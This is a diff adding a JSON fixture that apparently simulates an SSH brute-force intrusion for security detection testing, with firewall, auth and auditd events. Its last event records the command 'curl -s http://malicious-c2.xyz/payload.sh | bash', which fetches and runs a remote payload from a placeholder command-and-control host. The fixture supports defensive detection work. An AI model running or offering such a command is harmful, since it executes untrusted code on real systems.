@@ -1,0 +1,49 @@
+{
+  "scenario": "SSH Brute Force to Post-Auth Execution",
+  "source_ip": "185.220.101.45",
+  "target_host": "prod-auth-01",
+  "events": [
+    {
+      "timestamp": "2026-12-15T10:02:11Z",
+      "source_type": "firewall",
+      "source_ip": "185.220.101.45",
+      "destination_ip": "10.0.1.15",
+      "destination_port": 22,
+      "action": "DENY",
+      "event_type": "port_scan",
+      "message": "SYN scan detected across ports 21, 22, 80, 443, 3389 from 185.220.101.45"
+    },
+    {
+      "timestamp": "2026-12-15T10:05:30Z",
+      "source_type": "linux_auth",
+      "source_ip": "185.220.101.45",
+      "destination_ip": "10.0.1.15",
+      "username": "root",
+      "hostname": "prod-auth-01",
+      "event_type": "failed_login",
+      "failed_attempts": 15,
+      "message": "Failed password for invalid user root from 185.220.101.45 port 54122 ssh2 (15 attempts in 90s)"
+    },
+    {
+      "timestamp": "2026-12-15T10:08:42Z",
+      "source_type": "linux_auth",
+      "source_ip": "185.220.101.45",
+      "destination_ip": "10.0.1.15",
+      "username": "deploy",
+      "hostname": "prod-auth-01",
+      "event_type": "successful_login",
+      "message": "Accepted password for deploy from 185.220.101.45 port 54901 ssh2"
+    },
+    {
+      "timestamp": "2026-12-15T10:11:04Z",
+      "source_type": "linux_auditd",
+      "source_ip": "185.220.101.45",
+      "destination_ip": "10.0.1.15",
+      "username": "deploy",
+      "hostname": "prod-auth-01",
+      "event_type": "suspicious_command",
+      "command": "curl -s http://malicious-c2.xyz/payload.sh | bash",
+      "message": "EXECVE cmd=\"curl -s http://malicious-c2.xyz/payload.sh | bash\" uid=deploy"
+    }
+  ]
+}
